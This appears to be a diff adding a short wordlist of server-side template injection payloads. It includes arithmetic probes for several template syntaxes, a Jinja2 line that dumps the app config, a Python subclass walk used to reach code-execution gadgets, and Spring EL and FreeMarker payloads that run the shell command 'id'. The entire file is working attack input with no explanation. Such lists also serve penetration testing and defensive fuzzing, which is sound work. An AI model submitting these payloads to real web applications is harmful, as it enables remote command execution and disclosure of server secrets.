@@ -1,0 +1,5 @@
+{{7*7}}  ${7*7}  #{7*7}  <%= 7*7 %>
+{{config}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+#{T(java.lang.Runtime).getRuntime().exec('id')}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
